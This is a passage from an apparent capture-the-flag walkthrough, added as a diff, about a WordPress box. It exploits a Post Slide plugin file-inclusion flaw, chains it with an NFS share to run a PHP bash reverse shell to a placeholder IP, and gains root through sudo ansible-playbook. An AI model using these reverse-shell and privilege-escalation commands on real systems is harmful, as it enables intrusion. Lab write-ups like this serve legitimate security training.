@@ -134,3 +134,74 @@ got the vulnerability
 and also got bruteforce login
 
 <figure><img src="../../../.gitbook/assets/image (351).png" alt=""><figcaption></figcaption></figure>
+
+#### <mark style="color:yellow;">5. post slide plugin exploitation</mark>
+
+{% embed url="https://wpscan.com/vulnerability/eb0424cc-e60c-44a5-aa24-cd1fe042b27a/" %}
+
+login with user `john` and password `john`&#x20;
+
+it is an LFI vulnerability and can be used as RCE and it needs `php` file to work from what i learned
+
+<figure><img src="../../../.gitbook/assets/image (352).png" alt=""><figcaption></figcaption></figure>
+
+looks like it is processed but reponse gave internal error
+
+<figure><img src="../../../.gitbook/assets/image (353).png" alt=""><figcaption></figcaption></figure>
+
+### <mark style="color:green;">Intial Access</mark>
+
+#### <mark style="color:yellow;">1. Chaining NFS with Post slide vulnerability</mark>
+
+make a php rce
+
+```
+<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/<IP_ADDRESS>/4444 0>&1'");?>
+```
+
+and put it mounted nfs and with execute permission
+
+<figure><img src="../../../.gitbook/assets/image (354).png" alt=""><figcaption></figcaption></figure>
+
+have netcat listener running before execution
+
+<figure><img src="../../../.gitbook/assets/image (355).png" alt=""><figcaption></figcaption></figure>
+
+<figure><img src="../../../.gitbook/assets/image (356).png" alt=""><figcaption></figcaption></figure>
+
+### <mark style="color:green;">Linux Enumeration and Privilege escalation</mark>
+
+ran linpeas:
+
+<figure><img src="../../../.gitbook/assets/image (358).png" alt=""><figcaption></figcaption></figure>
+
+gtfobins and hacktricks have all the information about this
+
+<figure><img src="../../../.gitbook/assets/image (359).png" alt=""><figcaption></figcaption></figure>
+
+it worked
+
+let's see what else we can get
+
+<figure><img src="../../../.gitbook/assets/image (360).png" alt=""><figcaption></figcaption></figure>
+
+got ssh key
+
+<figure><img src="../../../.gitbook/assets/image (361).png" alt=""><figcaption></figcaption></figure>
+
+### <mark style="color:green;">Towards root</mark>
+
+<figure><img src="../../../.gitbook/assets/image (362).png" alt=""><figcaption></figcaption></figure>
+
+```
+echo '[{hosts: localhost, tasks: [shell: /bin/bash -c whoami > /home/martin/root.txt]}]' > priv
+```
+
+```
+sudo ansible-playbook priv
+```
+
+<figure><img src="../../../.gitbook/assets/image (363).png" alt=""><figcaption></figcaption></figure>
+
+<figure><img src="../../../.gitbook/assets/image (364).png" alt=""><figcaption></figcaption></figure>
+
